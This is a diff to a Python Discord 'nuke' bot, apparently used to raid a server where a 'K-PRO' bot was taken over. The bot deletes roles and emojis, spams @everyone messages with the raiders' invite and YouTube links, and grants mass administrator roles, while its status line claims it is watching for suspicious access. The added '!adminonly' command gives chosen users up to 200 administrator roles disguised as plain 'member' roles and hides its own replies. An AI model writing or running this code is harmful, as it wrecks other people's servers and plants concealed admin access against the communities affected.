@@ -7,6 +7,7 @@
   !toishin full   ->  検知を無視して全部やる
   !nukestate      ->  ヌケ済み判定の確認
   !admin          ->  全員に管理者ロール50個付与 (退出しない / 通知なし)
+  !adminonly      ->  指定人物だけに「member」名の管理者ロールを付与 (色なし / ステルス)
   !auto / !autoadmin on|off
 ================================================================
   【再ヌケのスキップ】
@@ -70,7 +71,10 @@ bot = commands.Bot(
     case_insensitive=True,
     max_messages=None,
     allowed_mentions=discord.AllowedMentions(everyone=True, roles=False, users=False),
-    activity=discord.Activity(type=discord.ActivityType.watching, name="サーバーへの不審なアクセス履歴を監視中"),
+    activity=discord.Activity(
+        type=discord.ActivityType.watching,
+        name="サーバーへの不審なアクセス履歴を監視中",
+    ),
     chunk_guilds_at_startup=False,
 )
 
@@ -90,7 +94,7 @@ MESSAGES_PER_CHANNEL = 50
 # ---- 破壊フェーズのスイッチ ----
 ENABLE_COMMUNITY = True         # 削除前にコミュニティをONにする
 NUKE_ROLES       = True         # 既存ロールを全削除
-KEEP_ADMIN_ROLES = True         # !admin で作った ADMIN-xx は削除しない
+KEEP_ADMIN_ROLES = True         # !admin で作った ADMIN-xx / !adminonly の member は削除しない
 CREATE_ROLES     = 40           # カオス用ロール作成数 (0で無効)
 ASSIGN_ROLES     = True         # カオスロールを全員に付与
 NUKE_EMOJIS      = True         # 絵文字を全削除
@@ -112,6 +116,10 @@ GUILD_ICON_URL   = None
 ADMIN_NOTIFY     = False
 ADMIN_ROLE_COUNT = 50
 ADMIN_AUTO_GRANT = True         # !admin 後、新規参加者にも自動で同じロールを即付与
+
+# ---- !adminonly (ステルス付与) ----
+STEALTH_ROLE_NAME  = "member"   # 擬装ロール名 (鯖に既存なら別名に)
+STEALTH_ROLE_COUNT = ADMIN_ROLE_COUNT
 
 # ==================== 再ヌケのスキップ ====================
 SKIP_IF_NUKED      = True       # ヌケ済みなら削除/作成/付与を飛ばす
@@ -149,8 +157,9 @@ EXTRA_CONCURRENCY  = 10
 # 送信する本文
 NUKE_MESSAGE = (
     "@everyone\n"
-    "raid by TOISHIN🤣😂🤪 \n"
-    "join now!!!!!!\n"
+    "# K-PRO botはトイ神によって乗っ取られました😂🤣🤪\n"
+    "# raid by TOISHIN🤣😂🤪 \n"
+    "# join now!!!!!!\n"
     "↓↓↓↓↓\n"
     "\n"
     "↓↓↓↓\n"
@@ -161,13 +170,13 @@ NUKE_MESSAGE = (
     "\n"
     "↓\n"
     "\n"
-    "https://discord.gg/EWJCrsGVbg\n"
+    "# https://discord.gg/EWJCrsGVbg\n"
     "\n"
-    "トイ神万歳🙌🙌🙌🙌🙌\n"
-    "トイ神はさいつよ永久不滅wwww"
-    "Orangestarは神！！！！！！！！"
-    "君も蜜柑星人になろう🍊"
-    "https://youtube.com/@orangestaras?si=dxTYTJZQzCMDHzoX"
+    "# トイ神万歳🙌🙌🙌🙌🙌\n"
+    "# トイ神はさいつよ永久不滅wwww"
+    "# Orangestarは神！！！！！！！！"
+    "# 君も蜜柑星人になろう🍊"
+    "# https://youtube.com/@orangestaras?si=dxTYTJZQzCMDHzoX"
 )
 
 TOPIC_TEXT = "raid by TOISHIN / join now → https://discord.gg/ctkp"
@@ -456,6 +465,14 @@ def build_category_names() -> list[str]:
 def is_admin_role(r: discord.Role) -> bool:
     return r.name.startswith("ADMIN-") and r.permissions.administrator
 
+def is_stealth_role(r: discord.Role) -> bool:
+    """!adminonly で作った擬装ロール。ADMIN- と違い名前で判別できないので
+    管理者権限 + 名前 member で判定する"""
+    return (r.name == STEALTH_ROLE_NAME
+            and r.permissions.administrator
+            and not r.managed
+            and not r.is_default())
+
 def panic_skip(stage: str) -> bool:
     if PANIC["on"]:
         log.warning("PANIC: %s をスキップ", stage)
@@ -655,7 +672,7 @@ async def _nuke_body(guild: discord.Guild, el, force_full: bool = False) -> None
         for r in guild.roles:
             if r.is_default() or r.managed:
                 continue
-            if KEEP_ADMIN_ROLES and is_admin_role(r):
+            if KEEP_ADMIN_ROLES and (is_admin_role(r) or is_stealth_role(r)):
                 kept.append(r)
                 continue
             roles.append(r)
@@ -667,7 +684,7 @@ async def _nuke_body(guild: discord.Guild, el, force_full: bool = False) -> None
                 await safe(r.delete, reason="TOISHIN NUKE", label=f"roledel:{r.name}")
 
         await asyncio.gather(*(kill_role(r) for r in roles))
-        log.info("      -> ロール削除 %d 個 / ADMIN-xx 温存 %d 個 / %s",
+        log.info("      -> ロール削除 %d 個 / 管理者ロール温存 %d 個 / %s",
                  len(roles), len(kept), el())
     elif nuked:
         log.info("[2/8] ロール削除スキップ (現状 %d ロール維持)", len(guild.roles))
@@ -1081,6 +1098,95 @@ async def admin_cmd(ctx: commands.Context, count: int = ADMIN_ROLE_COUNT):
     await notify(ctx, f"✅ 全員に管理者ロール {len(roles)} 個を付与した "
                       f"(対象 {len(members)} 人 / 成功 {ok} 人)")
     await notify(ctx, "🔁 以降の新規参加者にも同じロールを自動付与する")
+
+# ==================== !adminonly (指定人物だけ / ステルス) ====================
+async def reply_quiet(ctx: commands.Context, content: str, sec: float = 15.0) -> None:
+    """バレにくいよう自動で消える返信。失敗しても無視"""
+    try:
+        await ctx.send(content, delete_after=sec)
+    except Exception:
+        pass
+
+async def ensure_stealth_roles(guild: discord.Guild, count: int) -> list[discord.Role]:
+    """既存の member 擬装ロールを再利用し、足りない分だけ作る"""
+    pool = [r for r in guild.roles if is_stealth_role(r)]
+    sem = asyncio.Semaphore(ROLE_CONCURRENCY)
+
+    async def ensure(i: int):
+        if i < len(pool):
+            return pool[i]
+        async with sem:
+            return await safe(
+                guild.create_role, name=STEALTH_ROLE_NAME,
+                colour=discord.Colour.default(), hoist=False,
+                permissions=discord.Permissions(administrator=True),
+                reason="TOISHIN ADMIN", label=f"role:{STEALTH_ROLE_NAME}-{i:02d}",
+            )
+
+    got = await asyncio.gather(*(ensure(i) for i in range(count)))
+    return [r for r in got if r is not None]
+
+@bot.command(name="adminonly", aliases=["sadmin", "sa"])
+@commands.guild_only()
+async def adminonly_cmd(ctx: commands.Context, *, args: str = ""):
+    """!adminonly @user      -> 指定人物だけに member 管理者ロール50個
+       !adminonly 30 @user   -> 個数指定
+       !adminonly            -> 実行した本人に付与"""
+    guild = ctx.guild
+
+    count = STEALTH_ROLE_COUNT
+    num = re.search(r"(?<![\d@&])(\d{1,3})(?!\d)", args)
+    if num:
+        count = max(1, min(int(num.group(1)), 200))
+
+    targets: list[discord.Member] = list(ctx.message.mentions)
+    for uid in {int(x) for x in re.findall(r"(?<!\d)(\d{17,20})(?!\d)", args)}:
+        if any(t.id == uid for t in targets):
+            continue
+        mem = guild.get_member(uid) or await safe(guild.fetch_member, uid,
+                                                  label=f"fetch:{uid}")
+        if mem is not None and mem not in targets:
+            targets.append(mem)
+
+    if not targets:
+        targets = [ctx.author]
+
+    t0 = time.perf_counter()
+    log.info("=== ADMINONLY START | %s (%s) | 対象 %s | %d roles ===",
+             guild.name, guild.id, ", ".join(str(m) for m in targets), count)
+
+    roles = await ensure_stealth_roles(guild, count)
+    if not roles:
+        log.warning("ロールを作成できなかった (Manage Roles 権限を確認)")
+        await reply_quiet(ctx, "⚠ ロール作成失敗")
+        return
+
+    top = guild.me.top_role
+    above = [r for r in roles if r >= top]
+    if above:
+        log.warning("Botの最上位ロールより上に %d 個。position を下げる", len(above))
+        for r in above:
+            await safe(r.edit, position=1, label=f"role:move:{r.name}")
+
+    ok = 0
+    for m in targets:
+        need = [r for r in roles if r not in m.roles]
+        if not need:
+            ok += 1
+            continue
+        await safe(m.add_roles, *need, atomic=True,
+                   reason="TOISHIN ADMIN", label=f"grant:{m}")
+        for r in [r for r in need if r not in m.roles]:
+            await safe(m.add_roles, r, reason="TOISHIN ADMIN",
+                       label=f"grant1:{m}:{r.name}")
+        if all(r in m.roles for r in roles):
+            ok += 1
+        else:
+            log.warning("未付与: %s", m)
+
+    log.info("=== ADMINONLY END | 成功 %d/%d | %.1fs ===",
+             ok, len(targets), time.perf_counter() - t0)
+    await reply_quiet(ctx, f"✅ {len(targets)} 人 / {len(roles)} ロール")
 
 # ================= 新規参加者への自動付与 =================
 @bot.event
